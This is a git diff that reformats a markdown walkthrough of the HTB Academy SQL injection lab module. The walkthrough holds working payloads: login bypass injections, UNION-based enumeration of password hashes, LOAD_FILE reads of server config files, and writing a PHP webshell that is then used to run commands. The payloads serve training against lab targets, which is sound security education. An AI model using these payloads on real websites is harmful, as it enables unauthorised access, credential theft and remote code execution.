@@ -60,7 +60,6 @@ Credentials will be provided by the sections, unless specified otherwise.
 This method will be referred as 'default login' throughout the module.
 
 
-
 ### Intro to MySQL
 
 > **Lab Question (Page 2)**: Connect to the database using the MySQL client from the command line. Use the 'show databases;' command to list databases in the DBMS. What is the name of the first database?
@@ -86,7 +85,6 @@ to display the databases:
 *_Figure 2.2 — Lab execution and output verification (Page 2)_*
 
 
-
 ### SQL Statements
 
 > **Lab Question (Page 3)**: What is the department number for the 'Development' department?
@@ -101,7 +99,6 @@ database:
 ```bash
 use employees;
 ```
-
 
 
 Now our queries will apply on the employee's database. Next, we have to look
@@ -122,9 +119,6 @@ Lets take a look at its columns:
 *_Figure 3.2 — Lab execution and output verification (Page 3)_*
 
 
-
-### use the query
-
 describe departments;
 
 We have 'dept_name' and 'dept_no', we are provided with the 'dept_name'
@@ -140,7 +134,6 @@ select dept_no from departments where dept_name =
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p004_02.jpg)
 *_Figure 4.2 — Lab execution and output verification (Page 4)_*
-
 
 
 ### Query Results
@@ -169,7 +162,6 @@ and DATE(hire_date) = '1990-01-01';
 *_Figure 5.2 — Lab execution and output verification (Page 5)_*
 
 
-
 ### SQL Operators
 
 > **Lab Question (Page 6)**: In the 'titles' table, what is the number of records WHERE the employee number is greater than 10000 OR their title does NOT contain 'engineer'?
@@ -183,7 +175,6 @@ continuing from the previous section - let's check 'titles' columns first:
 describe titles;
 
 
-
 Now that we know the name of the columns, lets run the query:
 select COUNT(*) from titles where emp_no > 10000 or title
 not like '%engineer%';
@@ -193,7 +184,6 @@ not like '%engineer%';
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p006_02.jpg)
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
-
 
 
 ### Subverting Query Logic
@@ -209,7 +199,6 @@ lets enter the target machine URL in the browser:
 `http://<target-IP>:<target-port>`
 
 
-
 There are several sql injections we can do here:
 Method 1: we will use 'or injection':
 userame:
@@ -222,9 +211,6 @@ password: `<any>`
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p007_02.jpg)
 *_Figure 7.2 — Lab execution and output verification (Page 7)_*
 
-
-
-### Username
 
 Method 2: we will use comment:
 Username:
@@ -241,7 +227,6 @@ password:`<any>`:
 *_Figure 8.3 — Lab execution and output verification (Page 8)_*
 
 
-
 ### Using Comments
 
 > **Lab Question (Page 9)**: Login as the user with the id 5 to get the flag.
@@ -253,7 +238,7 @@ password:`<any>`:
 
 we will use the query:
 Username:
-<invalid username>') or (id = 5) --
+&lt;invalid username>') or (id = 5) --
 password: `<any>`
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p009_01.jpg)
@@ -261,7 +246,6 @@ password: `<any>`
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p009_02.jpg)
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
-
 
 
 ### Union Clause
@@ -295,7 +279,6 @@ departments) AS combined;
 *_Figure 10.3 — Lab execution and output verification (Page 10)_*
 
 
-
 ### Union Injection
 
 > **Lab Question (Page 11)**: Use a Union injection to get the result of 'user()'
@@ -327,9 +310,6 @@ However we can run my-sql injection here, lets try random payload to test it:
 *_Figure 11.3 — Lab execution and output verification (Page 11)_*
 
 
-
-### We will repeat the process for values 3,4... and 5
-
 We will repeat the process for values 3,4... and 5:
 ' order by 5-- -
 
@@ -351,7 +331,6 @@ jp' UNION SELECT 1,user(),3,4-- -
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
 
 
-
 ### Database Enumeration
 
 > **Lab Question (Page 13)**: What is the password hash for 'newuser' stored in the 'users' table in the 'ilfreight' database?
@@ -367,7 +346,6 @@ WHERE username='newuser'-- -
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p013_01.png)
 *_Figure 13.1 — Lab execution and output verification (Page 13)_*
-
 
 
 ### Reading Files
@@ -399,9 +377,6 @@ we get this:
 *_Figure 14.1 — Lab execution and output verification (Page 14)_*
 
 
-
-### the source code (right click  →  'View Page Source')
-
 The whole source code doesn't renders well on the browser so lets read it on
 the source code (right click  →  'View Page Source'):
 
@@ -419,7 +394,6 @@ jp' UNION SELECT 1, LOAD_FILE("/var/www/html/config.php"),
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p015_03.jpg)
 *_Figure 15.3 — Lab execution and output verification (Page 15)_*
-
 
 
 ### Writing Files
@@ -454,9 +428,6 @@ The page itself wont show anything interesting here.
 *_Figure 16.2 — Lab execution and output verification (Page 16)_*
 
 
-
-### to test the webshell
-
 However lets go in the browser to
 `http://<target-IP>:<target-port>/shell.php?0=id`
 to test the webshell:
@@ -465,7 +436,6 @@ It works!
 
 Now we need to find the flag, it would be in the parent directory:
 `http://<target-IP>:<target-port>/shell.php?0=ls ..`
-
 
 
 Lets take it:
@@ -479,7 +449,6 @@ Lets take it:
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p017_03.jpg)
 *_Figure 17.3 — Lab execution and output verification (Page 17)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -513,9 +482,6 @@ detect. *
 *_Figure 18.2 — Lab execution and output verification (Page 18)_*
 
 
-
-### First lets confirm we have the permissions to do so
-
 We get to the dashboard page, where we can see some payroll information,
 and more importantly – search field which is sql-injection vulnerable.
 We will use it to write a php webshell file (we of course know the website is
@@ -542,9 +508,6 @@ access denied. *
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/sql-injection-fundamentals/p019_02.png)
 *_Figure 19.2 — Lab execution and output verification (Page 19)_*
 
-
-
-### lets test the webshell on the brower URL
 
 We won't see anything  on the dashboard after the file write query, however –
 lets test the webshell on the brower URL:
